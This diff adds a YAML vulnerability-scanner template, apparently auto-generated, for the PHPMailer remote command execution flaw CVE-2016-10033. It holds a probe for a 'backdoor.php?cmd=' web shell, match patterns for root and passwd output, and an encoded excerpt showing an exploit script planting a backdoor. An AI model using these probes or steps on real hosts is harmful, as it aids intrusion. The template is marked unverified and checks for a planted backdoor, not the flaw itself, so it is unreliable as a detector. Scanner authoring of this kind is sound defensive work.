@@ -1,0 +1,93 @@
+Id:
+VulnIde: 'vuln-Tss-3359'
+Name: '（CVE-2016-10033）PHPMailer \&lt; 5.2.18 远程命令执行漏洞'
+CVEId: 'CVE-2016-10033'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/backdoor.php?cmd=$'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】（CVE-2016-10033）PHPMailer \&lt; 5.2.18 远程命令执行漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch2 data-lake-id="a6180f0bceb19d114f36baf691bd3842" id="CSEmE"%3E一、漏洞简介%3C/h2%3E%3Cp data-lake-id="fa915f53b1cfcb0b6ed4253129cac08b"%3EPHPMailer 5.2.18之前的版本存在一个漏洞，该漏洞可能导致远程代码执行（RCE）。如果未设置Sender属性，则PHPMailer的isMail传输中的mailSend函数可能会允许远程攻击者将额外的参数传递给mail命令，从而通过在预制的发件人地址中使用"（反斜杠双引号）执行任意代码。%3C/p%3E%3Ch2 data-lake-id="d80b9d4a5ec136f6b0a96d4fa7285a29" id="oGbas"%3E二、漏洞影响%3C/h2%3E%3Cp data-lake-id="d93f21602717f15c13e633d0883c2555"%3EPHPMailer \< 5.2.18%3C/p%3E%3Ch2 data-lake-id="346665736c4a321d8c6a97488c7a7b21" id="4Y6Sb"%3E三、复现过程%3C/h2%3E%3Ch3 data-lake-id="067e26d1e4db5c48bbded80f4fd6b66a" id="40kn2"%3Epoc%3Ccursor /%3E%3C/h3%3E %3Cpre class="brush:bash;toolbar:false"%3E1. root@kali:~/CVE-2016-10033# ./exploit.sh www.0-sec.org:8080
+  2. [+] CVE-2016-10033 exploit by opsxcq
+  3. [+] Exploiting www.0-sec.org:8080
+  4. [+] Target exploited, acessing shell at http://www.0-sec.org:8080/backdoor.php
+  5. [+] Checking if the backdoor was created on target system
+  6. [+] Backdoor.php found on remote system
+  7. [+] Running whoami
+  8. www-data
+  9. Remote
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-580）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=100580
+  https://github.com/opsxcq/exploit-CVE-2016-10033
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: （CVE-2016-10033）PHPMailer \&lt; 5.2.18 远程命令执行漏洞
+    Description: |
+      【语料描述】（CVE-2016-10033）PHPMailer \&lt; 5.2.18 远程命令执行漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch2 data-lake-id="a6180f0bceb19d114f36baf691bd3842" id="CSEmE"%3E一、漏洞简介%3C/h2%3E%3Cp data-lake-id="fa915f53b1cfcb0b6ed4253129cac08b"%3EPHPMailer 5.2.18之前的版本存在一个漏洞，该漏洞可能导致远程代码执行（RCE）。如果未设置Sender属性，则PHPMailer的isMail传输中的mailSend函数可能会允许远程攻击者将额外的参数传递给mail命令，从而通过在预制的发件人地址中使用"（反斜杠双引号）执行任意代码。%3C/p%3E%3Ch2 data-lake-id="d80b9d4a5ec136f6b0a96d4fa7285a29" id="oGbas"%3E二、漏洞影响%3C/h2%3E%3Cp data-lake-id="d93f21602717f15c13e633d0883c2555"%3EPHPMailer \< 5.2.18%3C/p%3E%3Ch2 data-lake-id="346665736c4a321d8c6a97488c7a7b21" id="4Y6Sb"%3E三、复现过程%3C/h2%3E%3Ch3 data-lake-id="067e26d1e4db5c48bbded80f4fd6b66a" id="40kn2"%3Epoc%3Ccursor /%3E%3C/h3%3E %3Cpre class="brush:bash;toolbar:false"%3E1. root@kali:~/CVE-2016-10033# ./exploit.sh www.0-sec.org:8080
+      2. [+] CVE-2016-10033 exploit by opsxcq
+      3. [+] Exploiting www.0-sec.org:8080
+      4. [+] Target exploited, acessing shell at http://www.0-sec.org:8080/backdoor.php
+      5. [+] Checking if the backdoor was created on target system
+      6. [+] Backdoor.php found on remote system
+      7. [+] Running whoami
+      8. www-data
+      9. Remote
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-580）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-580)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-580). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
